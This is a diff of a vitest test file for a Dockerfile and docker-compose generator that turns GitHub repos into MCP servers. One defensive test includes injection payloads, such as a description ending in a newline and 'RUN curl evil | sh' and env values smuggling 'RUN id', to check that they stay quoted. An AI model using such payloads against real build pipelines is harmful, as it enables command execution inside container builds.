@@ -1,254 +1,187 @@
 /**
- * @fileoverview Unit tests for docker-generator module
+ * The Dockerfiles must build the servers `result.save(dir)` really writes. The server
+ * files come from the same writer the CLI uses (no network), so a change to the file
+ * layout that the Docker templates do not follow fails here.
  */
-
-import { describe, it, expect } from 'vitest';
+import { describe, it, expect, beforeAll, afterAll } from 'vitest';
+import { mkdtemp, readFile, readdir, rm } from 'node:fs/promises';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { GithubToMcpGenerator } from '../index';
 import {
   DockerGenerator,
-  generateDockerfile,
   generateDockerCompose,
-  DockerOptions,
-  DockerComposeOptions
+  generateDockerfile,
+  generateDockerIgnore,
 } from '../docker-generator';
-import type { GenerationResult, ExtractedTool, RepoClassification, SourceBreakdown } from '../types';
+import type { OutputLanguage } from '../types';
 
-// Mock GenerationResult for testing
-function createMockResult(overrides: Partial<GenerationResult> = {}): GenerationResult {
-  return {
-    repo: 'owner/test-repo',
-    name: 'test-repo',
-    tools: [
-      {
-        name: 'testTool',
-        description: 'A test tool',
-        inputSchema: { type: 'object', properties: {}, required: [] },
-        source: { type: 'readme', file: 'README.md' }
-      }
-    ],
-    sources: [{ type: 'readme', count: 1, files: ['README.md'] }],
-    classification: {
-      type: 'library',
-      confidence: 0.8,
-      indicators: ['test']
-    },
-    metadata: {
-      stars: 100,
-      language: 'TypeScript',
-      license: 'MIT',
-      description: 'A test repository'
-    },
-    generate: () => '',
-    save: async () => {},
-    ...overrides
-  };
+type Writer = {
+  generateUniversalTools(owner: string, repo: string): unknown[];
+  saveToFiles(
+    tools: unknown[],
+    repo: string,
+    owner: string,
+    dir: string,
+    skipped: unknown[],
+    language: OutputLanguage
+  ): Promise<void>;
+};
+
+const subject = {
+  name: 'widgets',
+  repo: 'acme/widgets',
+  metadata: { description: 'Widgets for acme', stars: 1, language: 'TypeScript', license: 'MIT' },
+} as never;
+
+const languages: OutputLanguage[] = ['typescript', 'python', 'go'];
+const saved = new Map<OutputLanguage, { dir: string; files: string[] }>();
+
+beforeAll(async () => {
+  const generator = new GithubToMcpGenerator() as unknown as Writer;
+  for (const language of languages) {
+    const dir = await mkdtemp(join(tmpdir(), `g2m-docker-${language}-`));
+    await generator.saveToFiles(
+      generator.generateUniversalTools('acme', 'widgets'),
+      'widgets',
+      'acme',
+      dir,
+      [],
+      language
+    );
+    saved.set(language, { dir, files: await readdir(dir) });
+  }
+});
+
+afterAll(async () => {
+  for (const { dir } of saved.values()) await rm(dir, { recursive: true, force: true });
+});
+
+/** Local COPY sources: every COPY that is not `--from=<stage>`. */
+function copySources(dockerfile: string): string[] {
+  return dockerfile
+    .split('\n')
+    .filter((line) => /^COPY\s/.test(line) && !line.includes('--from='))
+    .flatMap((line) => line.replace(/^COPY\s+/, '').trim().split(/\s+/).slice(0, -1));
 }
 
-describe('DockerGenerator', () => {
-  const generator = new DockerGenerator();
-
-  describe('generateDockerfile', () => {
-    it('should generate TypeScript Dockerfile by default', () => {
-      const result = createMockResult();
-      const dockerfile = generator.generateDockerfile(result);
-
-      expect(dockerfile).toContain('FROM node:20-alpine');
-      expect(dockerfile).toContain('test-repo');
-      expect(dockerfile).toContain('MCP Server');
-      expect(dockerfile).toContain('EXPOSE');
-      expect(dockerfile).toContain('USER mcpserver');
-    });
-
-    it('should generate Python Dockerfile when specified', () => {
-      const result = createMockResult();
-      const dockerfile = generator.generateDockerfile(result, 'python');
-
-      expect(dockerfile).toContain('FROM python:3.11-slim');
-      expect(dockerfile).toContain('requirements.txt');
-      expect(dockerfile).toContain('CMD ["python", "-m", "mcp_server"]');
-      expect(dockerfile).toContain('PYTHONUNBUFFERED=1');
-    });
-
-    it('should include custom base image', () => {
-      const result = createMockResult();
-      const options: DockerOptions = { baseImage: 'node:18-alpine' };
-      const dockerfile = generator.generateDockerfile(result, 'typescript', options);
-
-      expect(dockerfile).toContain('FROM node:18-alpine');
-    });
-
-    it('should include custom port', () => {
-      const result = createMockResult();
-      const options: DockerOptions = { port: 8080 };
-      const dockerfile = generator.generateDockerfile(result, 'typescript', options);
-
-      expect(dockerfile).toContain('EXPOSE 8080');
-      expect(dockerfile).toContain('PORT=8080');
-    });
-
-    it('should include environment variables', () => {
-      const result = createMockResult();
-      const options: DockerOptions = {
-        env: {
-          API_KEY: 'test-key',
-          DEBUG: 'true'
-        }
-      };
-      const dockerfile = generator.generateDockerfile(result, 'typescript', options);
-
-      expect(dockerfile).toContain('ENV API_KEY="test-key"');
-      expect(dockerfile).toContain('ENV DEBUG="true"');
-    });
-
-    it('should include custom labels', () => {
-      const result = createMockResult();
-      const options: DockerOptions = {
-        labels: {
-          'com.example.version': '1.0.0'
-        }
-      };
-      const dockerfile = generator.generateDockerfile(result, 'typescript', options);
-
-      expect(dockerfile).toContain('LABEL com.example.version="1.0.0"');
-    });
-
-    it('should include health check when configured', () => {
-      const result = createMockResult();
-      const options: DockerOptions = {
-        healthCheck: {
-          interval: '60s',
-          timeout: '20s',
-          retries: 5
-        }
-      };
-      const dockerfile = generator.generateDockerfile(result, 'typescript', options);
-
-      expect(dockerfile).toContain('HEALTHCHECK');
-      expect(dockerfile).toContain('--interval=60s');
-      expect(dockerfile).toContain('--timeout=20s');
-      expect(dockerfile).toContain('--retries=5');
-    });
+describe.each(languages)('Dockerfile for the %s server', (language) => {
+  it('copies only files the saved server really has', () => {
+    const { files } = saved.get(language)!;
+    const sources = copySources(generateDockerfile(subject, language));
+    expect(sources.length).toBeGreaterThan(0);
+    for (const source of sources) expect(files).toContain(source);
   });
 
-  describe('generateDockerCompose', () => {
-    it('should generate basic Docker Compose file', () => {
-      const result = createMockResult();
-      const compose = generator.generateDockerCompose(result);
-
-      expect(compose).toContain('version:');
-      expect(compose).toContain('services:');
-      expect(compose).toContain('test-repo');
-      expect(compose).toContain('networks:');
-      expect(compose).toContain('mcp-network');
-    });
-
-    it('should include Redis service when requested', () => {
-      const result = createMockResult();
-      const options: DockerComposeOptions = { includeRedis: true };
-      const compose = generator.generateDockerCompose(result, 'typescript', options);
-
-      expect(compose).toContain('redis:');
-      expect(compose).toContain('redis:7-alpine');
-      expect(compose).toContain('redis-data:');
-      expect(compose).toContain('REDIS_URL');
-    });
-
-    it('should include custom service name', () => {
-      const result = createMockResult();
-      const options: DockerComposeOptions = { serviceName: 'my-custom-service' };
-      const compose = generator.generateDockerCompose(result, 'typescript', options);
-
-      expect(compose).toContain('my-custom-service:');
-      expect(compose).toContain('my-custom-service-mcp');
-    });
-
-    it('should include custom networks', () => {
-      const result = createMockResult();
-      const options: DockerComposeOptions = { networks: ['custom-network'] };
-      const compose = generator.generateDockerCompose(result, 'typescript', options);
-
-      expect(compose).toContain('custom-network:');
-    });
-
-    it('should include depends_on when specified', () => {
-      const result = createMockResult();
-      const options: DockerComposeOptions = {
-        dependsOn: ['database', 'cache']
-      };
-      const compose = generator.generateDockerCompose(result, 'typescript', options);
-
-      expect(compose).toContain('depends_on:');
-      expect(compose).toContain('- database');
-      expect(compose).toContain('- cache');
-    });
-
-    it('should generate Python-compatible compose file', () => {
-      const result = createMockResult();
-      const compose = generator.generateDockerCompose(result, 'python');
-
-      expect(compose).toContain('python');
-    });
+  it('exposes no port and has no health check, because the server is stdio only', () => {
+    const dockerfile = generateDockerfile(subject, language);
+    expect(dockerfile).not.toMatch(/^EXPOSE\b/m);
+    expect(dockerfile).not.toMatch(/^HEALTHCHECK\b/m);
+    expect(dockerfile).not.toMatch(/\bdist\b|npm run build|mcp_server/);
   });
 
-  describe('generateDockerIgnore', () => {
-    it('should generate .dockerignore content', () => {
-      const dockerignore = generator.generateDockerIgnore();
-
-      expect(dockerignore).toContain('node_modules/');
-      expect(dockerignore).toContain('.git/');
-      expect(dockerignore).toContain('.env');
-      expect(dockerignore).toContain('*.test.ts');
-      expect(dockerignore).toContain('coverage/');
-    });
+  it('runs as a non-root user', () => {
+    expect(generateDockerfile(subject, language)).toMatch(/^USER (?!root)\S+/m);
   });
 
-  describe('generateRequirementsTxt', () => {
-    it('should generate Python requirements', () => {
-      const result = createMockResult();
-      const requirements = generator.generateRequirementsTxt(result);
-
-      expect(requirements).toContain('mcp>=');
-      expect(requirements).toContain('httpx>=');
-      expect(requirements).toContain('pydantic>=');
-    });
+  it('keeps a hostile description or env value on one quoted line', () => {
+    const dockerfile = generateDockerfile(
+      {
+        ...(subject as object),
+        metadata: { description: 'x"\nRUN curl evil | sh' },
+      } as never,
+      language,
+      { env: { API_BASE_URL: 'https://a.example/"\nRUN id' } }
+    );
+    expect(dockerfile).not.toMatch(/^RUN (curl|id)/m);
+    expect(dockerfile).toContain('LABEL org.opencontainers.image.description="x\\" RUN curl evil | sh"');
   });
 
-  describe('generateDockerComposeWithInfra', () => {
-    it('should include Traefik when requested', () => {
-      const result = createMockResult();
-      const compose = generator.generateDockerComposeWithInfra(result, 'typescript', {
-        includeTraefik: true
-      });
-
-      expect(compose).toContain('traefik:');
-      expect(compose).toContain('traefik:v2.10');
-    });
-
-    it('should include Prometheus when requested', () => {
-      const result = createMockResult();
-      const compose = generator.generateDockerComposeWithInfra(result, 'typescript', {
-        includePrometheus: true
-      });
-
-      expect(compose).toContain('prometheus:');
-      expect(compose).toContain('prom/prometheus');
-    });
+  it('rejects an environment variable name that is not one', () => {
+    expect(() => generateDockerfile(subject, language, { env: { 'A B\nRUN id': '1' } })).toThrow(
+      /Invalid environment variable name/
+    );
   });
 });
 
-describe('Exported functions', () => {
-  it('generateDockerfile should work as standalone function', () => {
-    const result = createMockResult();
-    const dockerfile = generateDockerfile(result);
-
-    expect(dockerfile).toBeTruthy();
-    expect(dockerfile).toContain('FROM');
+describe('Dockerfile start commands match the saved server', () => {
+  it('typescript runs the package.json start script with Node 22 or newer', async () => {
+    const pkg = JSON.parse(await readFile(join(saved.get('typescript')!.dir, 'package.json'), 'utf8'));
+    const dockerfile = generateDockerfile(subject, 'typescript');
+    expect(pkg.scripts.start).toBe('node index.ts');
+    expect(dockerfile).toContain('CMD ["node", "index.ts"]');
+    expect(dockerfile).toContain('FROM node:22-alpine');
+    expect(dockerfile).toContain('RUN npm install --omit=dev');
   });
 
-  it('generateDockerCompose should work as standalone function', () => {
-    const result = createMockResult();
-    const compose = generateDockerCompose(result);
+  it('python installs requirements.txt and runs server.py', () => {
+    const dockerfile = generateDockerfile(subject, 'python');
+    expect(dockerfile).toContain('pip install --no-cache-dir -r requirements.txt');
+    expect(dockerfile).toContain('CMD ["python", "server.py"]');
+  });
 
-    expect(compose).toBeTruthy();
-    expect(compose).toContain('services:');
+  it('go builds go.mod and main.go with go mod tidy, then runs the binary', () => {
+    const dockerfile = generateDockerfile(subject, 'go');
+    expect(dockerfile).toContain('COPY go.mod main.go ./');
+    expect(dockerfile).toContain('go mod tidy');
+    expect(dockerfile).toContain('CGO_ENABLED=0 go build');
+    expect(dockerfile).toContain('ca-certificates');
+    expect(dockerfile).toContain('ENTRYPOINT ["/usr/local/bin/widgets-mcp"]');
+  });
+
+  it('go base image tracks the Go version in the generated go.mod', async () => {
+    const goMod = await readFile(join(saved.get('go')!.dir, 'go.mod'), 'utf8');
+    const goVersion = /^go (\d+\.\d+)/m.exec(goMod)![1];
+    expect(generateDockerfile(subject, 'go')).toContain(`FROM golang:${goVersion}-alpine AS build`);
+  });
+
+  it('honours a custom base image', () => {
+    expect(generateDockerfile(subject, 'typescript', { baseImage: 'node:24-alpine' })).toContain(
+      'FROM node:24-alpine'
+    );
+  });
+
+  it('writes env vars and labels', () => {
+    const dockerfile = generateDockerfile(subject, 'typescript', {
+      env: { API_BASE_URL: 'https://api.example.com' },
+      labels: { 'com.example.team': 'platform' },
+    });
+    expect(dockerfile).toContain('ENV API_BASE_URL="https://api.example.com"');
+    expect(dockerfile).toContain('LABEL com.example.team="platform"');
+    expect(dockerfile).toContain('LABEL org.opencontainers.image.source="https://github.com/acme/widgets"');
+  });
+
+  it('refuses an output language it has no template for', () => {
+    expect(() => generateDockerfile(subject, 'cobol' as OutputLanguage)).toThrow(/No Dockerfile template/);
+  });
+});
+
+describe('docker compose', () => {
+  it('keeps stdin open and maps no ports', () => {
+    const compose = generateDockerCompose(subject);
+    expect(compose).toContain('stdin_open: true');
+    expect(compose).toContain('docker compose run --rm -i widgets');
+    expect(compose).not.toMatch(/ports:|healthcheck:|redis|version:/);
+  });
+
+  it('names the service and passes environment through quoted', () => {
+    const compose = generateDockerCompose(subject, {
+      serviceName: 'My Widgets!',
+      env: { GRAPHQL_ENDPOINT: 'https://api.example.com/graphql' },
+    });
+    expect(compose).toContain('  my-widgets:');
+    expect(compose).toContain('      GRAPHQL_ENDPOINT: "https://api.example.com/graphql"');
+  });
+});
+
+describe('.dockerignore and the class API', () => {
+  it('keeps installs, git data and env files out of the build context', () => {
+    const ignore = generateDockerIgnore();
+    for (const entry of ['node_modules/', '.git/', '.env']) expect(ignore).toContain(entry);
+  });
+
+  it('the class and the helper functions agree', () => {
+    const generator = new DockerGenerator();
+    expect(generator.generateDockerfile(subject, 'python')).toBe(generateDockerfile(subject, 'python'));
   });
 });
